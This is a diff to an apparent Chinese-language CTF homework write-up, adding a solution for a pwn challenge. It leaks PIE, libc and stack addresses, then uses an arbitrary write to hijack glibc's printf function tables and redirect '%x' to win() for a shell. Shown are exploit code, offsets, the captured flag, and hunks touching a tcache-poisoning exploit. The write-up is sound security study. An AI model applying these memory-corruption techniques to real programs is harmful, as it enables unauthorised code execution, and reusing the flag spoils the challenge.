@@ -80,7 +80,7 @@ Cute slime
    `dl_iterate_phdr()`：遍歷程式載入的 ELF 物件（例如執行檔、共享函式庫），並呼叫 `LD_GIFT()`，由 `LD_GIFT()` 印出 Linux 動態連結器（ld-linux）的 base address
 
 ## 解題
-#### 流程
+##### 流程
 1. **獲得 ld base**：從 `LD_GIFT()` 獲得 ld  base address
 2. **洩漏 PIE**：
 	1. `ld_base + LD_R_DEBUG` 算出 `_r_debug` 位址，對 `+0x8`（`r_map` 欄位） tcache poisoning，拿到 `r_map` 指標
@@ -119,7 +119,7 @@ Cute slime
 1. 結束 `main()`，跳進 `win()` 執行 `system("/bin/sh")`，拿到 shell 
 
 
-#### 程式
+##### 實作
 1. offset 和位址用 Docker 內跑 `get_addr.py` 得出
    ```python
    LD_RTLD_GLOBAL = 0x3a040 
@@ -233,7 +233,119 @@ Cute slime
 
 
 # 2. 特別的愛給特別的你
+## 題目
 
+**特別的愛給特別的你**
+
+special love for special you
+並附了 nc 連線和原始檔案 `dist/share/chal.c`
+## 分析
+checksec
+![[HW3-4_checksec.png|359]]
+Full RELRO → GOT 唯讀，不能覆寫 GOT
+
+##### 程式碼
+```c
+void win(){
+    system("/bin/sh");
+}
+
+__attribute__((constructor)) void init_program(){
+    setvbuf(stdout, NULL, _IONBF, 0);
+    setvbuf(stdin, NULL, _IONBF, 0);
+    int lol = 67;
+    puts("Special gifts for a special you:");
+    printf("init_program: %p\n", init_program);
+    printf("puts: %p\n", puts);
+    printf("lol: %p\n", &lol);
+}
+
+int main(){
+    puts("An special arbitrary write for a special you!!!");
+    uint64_t *target = 0;
+    uint64_t value = 0;
+    scanf("%p %zx", &target, &value);
+    *target = value;
+    printf("write %lx -> %p\n", value, target);
+    _exit(0);
+}
+```
+- `init_program` 洩漏
+	- init_program 自己的位址 -> 可以推出 PIE base
+	- puts 的位址 -> 可以推出 libc base
+	- 區域變數 lol 的位址 -> 可以推出 stack 位址、main() 在 stack 上的固定偏移
+
+- `main()`
+  讀進一個位址（target）跟一個數值（value），並 `*target = value`
+  --> 任意寫入
+
+
+## 解題
+##### 流程
+1. 查找 offset 的值
+2. 第一次任意寫入：改 printf 的函式表，讓 `%x` 指向 stack 上存有 `main` 位址的位置
+   >`printf` 處理 `%lx` 時，glibc 會查 `x` 並呼叫裡面的指標
+   >-> 讀出的指標是 main -> 再次進入 main
+   
+   選在 `printf_function_table` / `printf_arginfo_table` 這兩個相鄰的 libc 全域變數交界，錯開 7 bytes，讓一次 8-byte 寫入從 `P+7` 開始，同時讓目標指標對齊在 `P+8`
+3. 第二次任意寫入：把 `win()` 的位址寫進二進位一塊可控、可讀寫的記憶體
+4. 第三次任意寫入：讓 `%x` 指向剛剛的記憶體（讓 `%x` 改為呼叫 `win`）
+   `printf` 處理 `%lx` 時，glibc 查出 `win()`
+5. 獲得 bin/sh
+
+##### 實作
+1. 在本地查找 offset 的值
+	```bash
+	readelf -sW chal | grep -E ' (init_program|win|main)$'
+	readelf -sW /lib/x86_64-linux-gnu/libc.so.6 | grep ' puts@@
+	```
+	![[HW3-4_offsets.png]]
+	- init = 0x1213
+	- win = 0x11f9
+	- puts = 0x8db60
+	
+	![[HW3-4_writable.png]]
+	- writable = 0x4000
+	
+	![[HW3-4_printf_table.png|323]]
+	- printf_table = 0x212700
+	
+	![[HW3-4_leak_stack.png|243]]![[HW3-4_ret_slot.png|650]]
+	- ret_offset = 0x6c
+
+2. 第一次任意寫入
+   ```python
+   printf_func_table = libcbase + p_table_offset
+
+	r.sendlineafter(
+	    b"An special arbitrary write for a special you!!!\n", 
+	    # 讓一次 8-byte 寫同時達成「把 1 寫到 printf_func_table+7」
+	    hex(printf_func_table + 0x7).encode() + b" " 
+	    + hex((1 | ((main_addr - (ord('x') * 8))) << 8)).encode()
+	)
+   ```
+
+3. 第二次任意寫入
+   ```python
+   writable = piebase + writable_offset
+	win_addr = piebase + win_offset
+	
+	r.sendlineafter(
+	    b"An special arbitrary write for a special you!!!\n", 
+	    hex(writable).encode() + b" " + hex(win_addr).encode()
+	)
+   ```
+4. 第三次任意寫入
+   ```python
+   r.sendlineafter(
+	    b"An special arbitrary write for a special you!!!\n", 
+	    hex(printf_func_table + 0x7).encode() 
+	    + b" " + hex((1 | ((writable - (ord('x') * 8))) << 8)).encode()
+	)
+   ```
+5. 獲得 flag
+	![[HW3-4_flag.png|492]]
+	flag = `CTF{This_Is_a_SpeCia1_LLOVE_FOR_y0U@Do_Y0u_L1k3_mY_lOv3???}`
 
 # 3. SimpleNote SP0
 
@@ -245,3 +357,15 @@ Cute slime
 # 5. 魔法少女まどか☆マギカ
 
 
+
+---
+## 題目
+
+**...**
+
+...
+並附了 nc 連線和原始檔案 `dist/share/chal.c`
+## 分析
+## 解題
+##### 流程
+##### 實作
